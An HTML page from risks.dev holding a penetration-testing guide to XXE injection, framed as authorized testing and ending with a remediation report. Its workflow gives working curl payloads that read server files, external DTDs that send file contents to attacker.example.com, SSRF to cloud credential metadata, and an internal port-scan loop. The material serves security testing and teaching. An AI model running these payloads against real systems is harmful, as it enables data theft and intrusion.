@@ -1,0 +1,393 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing for XXE Injection Vulnerabilities | risks.dev</title>
+<meta name="description" content="Discovering and exploiting XML External Entity injection vulnerabilities to read server files, perform SSRF, and exfiltrate data during authorized...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-for-xxe-injection-vulnerabilities">
+<meta property="og:title" content="Testing for XXE Injection Vulnerabilities | risks.dev">
+<meta property="og:description" content="Discovering and exploiting XML External Entity injection vulnerabilities to read server files, perform SSRF, and exfiltrate data during authorized...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-for-xxe-injection-vulnerabilities">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Testing for XXE Injection Vulnerabilities</h1>
+<p class="lead">Discovering and exploiting XML External Entity injection vulnerabilities to read server files, perform SSRF, and exfiltrate data during authorized penetration tests.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests when the application processes XML input (SOAP APIs, file uploads, RSS feeds)</li>
+<li>When testing APIs that accept <code>Content-Type: application/xml</code> or <code>text/xml</code></li>
+<li>For assessing XML parsers in file upload functionality (DOCX, XLSX, SVG, PDF)</li>
+<li>When evaluating SOAP-based web services for entity injection</li>
+<li>During security assessments of enterprise applications using XML configuration</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement for the target</li>
+<li><strong>Burp Suite Professional</strong>: For intercepting and modifying XML requests</li>
+<li><strong>XXEinjector</strong>: Automated XXE exploitation tool (<code>git clone https://github.com/enjoiz/XXEinjector.git</code>)</li>
+<li><strong>Out-of-band server</strong>: Burp Collaborator or interactsh for blind XXE detection</li>
+<li><strong>curl</strong>: For manual payload crafting and submission</li>
+<li><strong>Python</strong>: For building DTD hosting server</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-xml-processing-points">Step 1: Identify XML Processing Points</h3>
+<p>Find all application endpoints that accept or process XML data.</p>
+<pre tabindex="0"><code># Look for XML content types in Burp proxy history
+# Filter for: Content-Type: application/xml, text/xml, application/soap+xml
+
+# Test if JSON endpoints also accept XML
+# Original JSON request:
+curl -s -X POST \
+  -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;search&quot;:&quot;test&quot;}' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Try converting to XML:
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot;?&gt;&lt;root&gt;&lt;search&gt;test&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Check file upload endpoints for XML-based formats
+# DOCX, XLSX, PPTX, SVG, PDF, XML, RSS, ATOM, SOAP
+# These all contain XML that may be parsed server-side
+
+# Check for SOAP endpoints
+curl -s -X POST \
+  -H &quot;Content-Type: text/xml&quot; \
+  -H &quot;SOAPAction: \&quot;\&quot;&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot;?&gt;&lt;soap:Envelope xmlns:soap=&quot;http://schemas.xmlsoap.org/soap/envelope/&quot;&gt;&lt;soap:Body&gt;&lt;test/&gt;&lt;/soap:Body&gt;&lt;/soap:Envelope&gt;' \
+  &quot;https://target.example.com/ws/service&quot;</code></pre>
+<h3 id="s-step-2-test-for-basic-xxe-with-file-retrieval">Step 2: Test for Basic XXE with File Retrieval</h3>
+<p>Inject XML entities to read local files from the server.</p>
+<pre tabindex="0"><code># Basic XXE payload to read /etc/passwd
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Windows file read
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///c:/windows/win.ini&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Read application configuration files
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///var/www/html/config.php&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# PHP filter wrapper for base64 encoding (avoids XML parsing errors)
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;php://filter/convert.base64-encode/resource=/var/www/html/config.php&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;</code></pre>
+<h3 id="s-step-3-test-blind-xxe-with-out-of-band-detection">Step 3: Test Blind XXE with Out-of-Band Detection</h3>
+<p>When the entity value is not reflected in the response, use out-of-band techniques.</p>
+<pre tabindex="0"><code># Blind XXE with HTTP callback (use Burp Collaborator or interactsh)
+# Start interactsh: interactsh-client
+# Use the generated domain: abc123.oast.fun
+
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;http://abc123.oast.fun/xxe-test&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Check interactsh/Collaborator for incoming DNS or HTTP requests
+
+# Blind XXE with DNS exfiltration
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;http://xxe-confirmed.abc123.oast.fun&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Blind XXE via parameter entities (when regular entities are blocked)
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % xxe SYSTEM &quot;http://abc123.oast.fun/xxe-param&quot;&gt;
+  %xxe;
+]&gt;
+&lt;root&gt;&lt;search&gt;test&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;</code></pre>
+<h3 id="s-step-4-exfiltrate-data-via-out-of-band-xxe">Step 4: Exfiltrate Data via Out-of-Band XXE</h3>
+<p>Use external DTD to extract file contents through HTTP requests.</p>
+<pre tabindex="0"><code># Host a malicious DTD file on attacker server
+# Create file: evil.dtd
+cat &gt; /tmp/evil.dtd &lt;&lt; 'EOF'
+&lt;!ENTITY % file SYSTEM &quot;file:///etc/hostname&quot;&gt;
+&lt;!ENTITY % eval &quot;&lt;!ENTITY &amp;#x25; exfil SYSTEM 'http://attacker.example.com/?data=%file;'&gt;&quot;&gt;
+%eval;
+%exfil;
+EOF
+
+# Host the DTD
+cd /tmp &amp;&amp; python3 -m http.server 8888 &amp;
+
+# Send the XXE payload referencing the external DTD
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % dtd SYSTEM &quot;http://attacker.example.com:8888/evil.dtd&quot;&gt;
+  %dtd;
+]&gt;
+&lt;root&gt;&lt;search&gt;test&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# For multi-line file exfiltration, use FTP protocol
+# evil-ftp.dtd:
+cat &gt; /tmp/evil-ftp.dtd &lt;&lt; 'EOF'
+&lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+&lt;!ENTITY % eval &quot;&lt;!ENTITY &amp;#x25; exfil SYSTEM 'ftp://attacker.example.com/%file;'&gt;&quot;&gt;
+%eval;
+%exfil;
+EOF
+
+# Use xxeserv or similar FTP listener to capture multi-line output
+# python3 xxeserv.py --ftp --port 2121</code></pre>
+<h3 id="s-step-5-test-xxe-via-file-uploads">Step 5: Test XXE via File Uploads</h3>
+<p>Test XML parsing in document upload functionality.</p>
+<pre tabindex="0"><code># SVG file with XXE
+cat &gt; /tmp/xxe.svg &lt;&lt; 'EOF'
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE svg [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot; width=&quot;200&quot; height=&quot;200&quot;&gt;
+  &lt;text x=&quot;0&quot; y=&quot;20&quot;&gt;&amp;xxe;&lt;/text&gt;
+&lt;/svg&gt;
+EOF
+
+# Upload the SVG
+curl -s -X POST \
+  -F &quot;file=@/tmp/xxe.svg;type=image/svg+xml&quot; \
+  -b &quot;session=abc123&quot; \
+  &quot;https://target.example.com/api/upload/avatar&quot;
+
+# DOCX file with XXE (DOCX is a ZIP containing XML files)
+mkdir -p /tmp/xxe-docx
+cd /tmp/xxe-docx
+# Unzip a legitimate .docx file
+unzip /tmp/template.docx -d /tmp/xxe-docx
+
+# Inject XXE into [Content_Types].xml or document.xml
+# Add DTD with external entity to document.xml
+# Repackage: cd /tmp/xxe-docx &amp;&amp; zip -r /tmp/malicious.docx *
+
+# XLSX with XXE (same technique as DOCX)
+# Inject into xl/sharedStrings.xml or [Content_Types].xml</code></pre>
+<h3 id="s-step-6-test-xxe-for-server-side-request-forgery-ssrf">Step 6: Test XXE for Server-Side Request Forgery (SSRF)</h3>
+<p>Use XXE to make the server send requests to internal services.</p>
+<pre tabindex="0"><code># SSRF via XXE to cloud metadata
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;
+
+# Internal port scanning via XXE
+for port in 22 80 443 3306 5432 6379 8080 8443 9200; do
+  echo -n &quot;Port $port: &quot;
+  curl -s -X POST --max-time 5 \
+    -H &quot;Content-Type: application/xml&quot; \
+    -d &quot;&lt;?xml version=\&quot;1.0\&quot;?&gt;&lt;!DOCTYPE foo [&lt;!ENTITY xxe SYSTEM \&quot;http://127.0.0.1:$port/\&quot;&gt;]&gt;&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;&quot; \
+    &quot;https://target.example.com/api/search&quot; | head -c 100
+  echo
+done
+
+# Access internal services
+curl -s -X POST \
+  -H &quot;Content-Type: application/xml&quot; \
+  -d '&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;http://internal-admin.local:8080/admin&quot;&gt;
+]&gt;
+&lt;root&gt;&lt;search&gt;&amp;xxe;&lt;/search&gt;&lt;/root&gt;' \
+  &quot;https://target.example.com/api/search&quot;</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>XML External Entity</strong></td>
+<td>An entity defined in a DTD that references external resources via SYSTEM or PUBLIC keywords</td>
+</tr>
+<tr>
+<td><strong>DTD (Document Type Definition)</strong></td>
+<td>Defines the structure and legal elements of an XML document, including entity declarations</td>
+</tr>
+<tr>
+<td><strong>Internal Entity</strong></td>
+<td>Entity defined with a value directly in the DTD (<code>&lt;!ENTITY name &quot;value&quot;&gt;</code>)</td>
+</tr>
+<tr>
+<td><strong>External Entity</strong></td>
+<td>Entity that loads content from a URI (<code>&lt;!ENTITY name SYSTEM &quot;uri&quot;&gt;</code>)</td>
+</tr>
+<tr>
+<td><strong>Parameter Entity</strong></td>
+<td>Entity used within the DTD itself, prefixed with <code>%</code> (<code>&lt;!ENTITY % name SYSTEM &quot;uri&quot;&gt;</code>)</td>
+</tr>
+<tr>
+<td><strong>Blind XXE</strong></td>
+<td>XXE where entity values are not reflected in the response, requiring out-of-band exfiltration</td>
+</tr>
+<tr>
+<td><strong>Billion Laughs (DoS)</strong></td>
+<td>Recursive entity expansion attack causing exponential memory consumption</td>
+</tr>
+<tr>
+<td><strong>XXE to SSRF</strong></td>
+<td>Using XXE to make the server send HTTP requests to internal or external services</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Burp Suite Professional</strong></td>
+<td>Request interception, modification, and Collaborator for OOB detection</td>
+</tr>
+<tr>
+<td><strong>XXEinjector</strong></td>
+<td>Automated XXE exploitation with file exfiltration and SSRF capabilities</td>
+</tr>
+<tr>
+<td><strong>interactsh</strong></td>
+<td>Out-of-band interaction server for detecting blind XXE callbacks</td>
+</tr>
+<tr>
+<td><strong>xxeserv</strong></td>
+<td>Dedicated FTP/HTTP server for XXE data exfiltration</td>
+</tr>
+<tr>
+<td><strong>OWASP ZAP</strong></td>
+<td>Automated XXE scanning in active scan mode</td>
+</tr>
+<tr>
+<td><strong>DTD-Finder</strong></td>
+<td>Discovers DTD files on the server for entity injection</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-soap-api-file-read">Scenario 1: SOAP API File Read</h3>
+<p>A SOAP web service processes XML input without disabling external entities. Injecting a DTD with a SYSTEM entity in the SOAP body reads <code>/etc/passwd</code> and returns it in the SOAP response.</p>
+<h3 id="s-scenario-2-svg-upload-blind-xxe">Scenario 2: SVG Upload Blind XXE</h3>
+<p>An image upload feature accepts SVG files. The SVG is parsed server-side for thumbnail generation. Using a blind XXE payload in the SVG, server files are exfiltrated via out-of-band HTTP requests.</p>
+<h3 id="s-scenario-3-json-to-xml-content-type-switch">Scenario 3: JSON to XML Content-Type Switch</h3>
+<p>A REST API primarily uses JSON but the XML parser is also enabled. Switching <code>Content-Type</code> to <code>application/xml</code> and sending an XXE payload exposes server files through the API response.</p>
+<h3 id="s-scenario-4-docx-processing-xxe">Scenario 4: DOCX Processing XXE</h3>
+<p>A resume upload feature processes DOCX files. Injecting XXE into the <code>[Content_Types].xml</code> file within the DOCX archive triggers file read when the document is parsed server-side.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## XXE Injection Finding
+
+**Vulnerability**: XML External Entity (XXE) Injection
+**Severity**: Critical (CVSS 9.1)
+**Location**: POST /api/search (Content-Type: application/xml)
+**OWASP Category**: A05:2021 - Security Misconfiguration
+
+### Reproduction Steps
+1. Send POST request to /api/search with Content-Type: application/xml
+2. Include DTD with external entity: &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+3. Reference entity in XML body: &lt;search&gt;&amp;xxe;&lt;/search&gt;
+4. Server returns file contents in the response
+
+### Confirmed Impact
+- Local file read: /etc/passwd, /etc/hostname, application config files
+- SSRF: Accessed AWS metadata at 169.254.169.254
+- Internal network scanning: Identified internal services on ports 3306, 6379, 8080
+
+### Files Retrieved
+| File | Contents Summary |
+|------|-----------------|
+| /etc/passwd | 42 user accounts, service accounts identified |
+| /var/www/html/config.php | Database credentials in plaintext |
+| /etc/hostname | Internal hostname: prod-web-01 |
+
+### Recommendation
+1. Disable external entity processing in the XML parser
+2. Disable DTD processing entirely if not required
+3. Use JSON instead of XML where possible
+4. Implement input validation to reject DTD declarations in XML input
+5. Apply least-privilege file system permissions for the web server user</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-for-xxe-injection-vulnerabilities</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1048</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-xxeinjector">XXEinjector</a>, <a href="/wiki/security-tools#t-interactsh">interactsh</a>, <a href="/wiki/security-tools#t-xxeserv">xxeserv</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a>, <a href="/wiki/security-tools#t-dtd-finder">DTD-Finder</a></li>
+<li><a href="/skills/testing-for-xxe-injection-vulnerabilities/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/testing-for-xml-injection-vulnerabilities">Testing for XML Injection Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-soap-web-service-security-testing">Performing SOAP Web Service Security Testing</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-http-request-smuggling">Exploiting HTTP Request Smuggling</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-idor-vulnerabilities">Exploiting IDOR Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-server-side-request-forgery">Exploiting Server-Side Request Forgery</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
